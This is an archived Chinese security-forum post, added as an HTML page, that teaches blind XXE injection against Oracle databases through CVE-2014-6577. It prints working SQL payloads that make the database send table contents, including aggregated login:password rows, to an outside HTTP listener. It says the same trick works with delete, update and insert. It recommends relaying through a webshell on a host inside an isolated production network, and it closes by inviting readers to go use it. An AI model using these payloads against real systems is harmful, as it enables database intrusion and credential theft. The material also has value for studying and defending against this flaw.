@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>oracle 11g后db权限xxe盲注的快速获取大量数据的一些小技巧。</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>oracle 11g后db权限xxe盲注的快速获取大量数据的一些小技巧。</h1>
+
+<div class="meta">
+
+作者：issin
+
+<br>
+
+发布时间：2015-05-19 14:16:42
+
+<br>
+
+浏览：4777
+
+&nbsp;&nbsp;
+
+评论：6
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">oracle 11g后db权限xxe盲注的快速获取大量数据的一些小技巧。</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-05-19 14:16:42</span>
+<span class="meta_comments"><a href="articles-30065.html#comments">6</a></span>
+                        <span class="meta_author"><a href="members-profile-7062.html" title="issin" rel="author" class="article-meta-data"><i class="fa fa-user"></i>issin</a></span>
+                        <span class="meta_eyes">4777</span>
+                        <span class="meta_thumbs_up">4</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">利用CVE-2014-6577。<br>
+目标版本：11.2.0.3, 11.2.0.4, 12.1.0.1, 12.1.0.2，等（反正就是比较新的版本啦，对非dba用户的权限做了些许限制）<br>
+当然，如果你是dba权限注入点，或者可以union，error。可以直接跳过此文。<br>
+dba权限的话：oracle盲注用http可以通杀一条龙。不是本文重点，轻微提及。<br>
+测试环境：oracle 11gR2 64位，kali。<br>
+我们先用tmux开启3个窗口。左边2个分别以db用户test，dba用户system登录。右边用python快速开启53端口web服务。如下图。<br>
+python -m SimpleHTTPServer 53<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1505/15051913359175e7ad52b50c67.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1505/15051913359175e7ad52b50c67.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+接着我们用dba万能大法，http通道尝试。发现test用户网络连接被拒绝。而system不受任何影响。因为oracle版本号有空格。所以右方web状态码400,但我们要的数据已经出来。<br>
+oracle函数众多，有了dba，走遍天下也不怕。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1505/15051913355f8e70e7adc438cf.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1505/15051913355f8e70e7adc438cf.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+下面看一下目标table的数据结果。挑战目标是普通db权限如何一次获取整张表。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1505/15051913354b6e21b1fc403e9b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1505/15051913354b6e21b1fc403e9b.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+这里我们利用CVE-2014-6577(db甚至更小权限可以利用xml结构，跳过框架网络限制，建立http或者ftp通道)。<br>
+下图以http为例。ftp你自己开个nc或者wireshark抓个报文嘛。<br>
+netspi官网给出http简单payload和我们的改良版本：<div id="code0"><pre><code class="sql">//官网版本<br>
+select extractvalue(xmltype('&lt;?xml version="1.0" encoding="UTF-8"?&gt;&lt;!DOCTYPE root [ &lt;!ENTITY % remote SYSTEM "http://IP/test"&gt; %remote; %param1;]&gt;'),'/l') from dual;<br>
+<br>
+//乌云drops给出的阐释<br>
+select extractvalue(xmltype('&lt;?xml version="1.0" encoding="UTF-8"?&gt;&lt;!DOCTYPE root [ &lt;!ENTITY % remote SYSTEM "http://11.11.11.11/'||(SELECT TABLE_NAME FROM (SELECT ROWNUM AS R,TABLE_NAME FROM USER_TABLES) WHERE R=1)||'"&gt; %remote; %param1;]&gt;'),'/l') from dual;<br>
+<br>
+//其实小生在3个月前推特上看到，就做了些许跟进，小伙伴们不要又囊囊抄袭哈。<br>
+select extractvalue(xmltype('&lt;?xml version="1.0" encoding="UTF-8"?&gt;&lt;!DOCTYPE root [ &lt;!ENTITY % remote SYSTEM "http://127.0.0.1:53/'||(select listagg(login||chr(58)||pass,',') within group (order by id) from users where rownum&lt;5)||'"&gt; %remote; %param1;]&gt;'),'/l') from dual<br>
+再稍微讲讲里面的2个关键点哈。<br>
+[b]1：[/b]我们所需payload的添加，||是oracle的一个连接符。所以和dba万能http通道的原理类似。我们把所需的payload附加到后面即可。<br>
+[b]2：[/b]一次注入获取多行多列数据，oracle和mssql还是挺多这样的函数的。mysql也有，但是我遇到经常有字符长度限制，所以较为鸡肋。oracle的listagg，xmlagg，stragg等函数都可以实现。<br>
+下面是实验结果。</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1505/1505191335b3af09ec0040e188.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1505/1505191335b3af09ec0040e188.png" class="size-full visible animated" width="480px"></a></div><br>
+细心的小伙伴可能会发现我上面为什么限定了where rownum&lt;5。这个取前多少行自行决定。mssql一次error报错行数过多会导致二进制什么鬼的错误。所以我就是选5行，就是这么任性。<br>
+另外也可以写个脚本，oracle可以几十行几十行的注入。那样整张表很快就出来了。怎么发挥看你们哈。<br>
+对了。上面只是select测试解释。<br>
+常用payload中select，delete，update，insert都可以成功的。本人已测试。好了你们发挥去吧。<br>
+<br>
+注意点：为嘛要用python呢，因为很多生产环境是oracle内网隔离，但是time base和布尔盲注又太慢，你恰好又有个目标网内的一台linux的webshell。那么python走起呗。记得端口改到1024+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 注入点好的直接error，union。或者直接sqlmap。盲注：版本低的直接http，权限高的直接http，重要的事说3遍。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+参考资料：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fblog.netspi.com%2Fadvisory-xxe-injection-oracle-database-cve-2014-6577%2F" target="_blank">https://blog.netspi.com/advisory-xxe-injection-oracle-database-cve-2014-6577/</a><br>
+乌云drops(应该算各自独立完成)：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdrops.wooyun.org%2Fpapers%2F6035" target="_blank">http://drops.wooyun.org/papers/6035</a><br>
+注入相关姿势：<a href="https://twitter.com/dsrbr" target="_blank">https://twitter.com/dsrbr</a>&nbsp; &nbsp;（看dsrbr大神的就差不多了）</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/70/62_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-7062.html"><span>issin</span></a><span class="posts">7篇文章</span><span class="posts">42篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
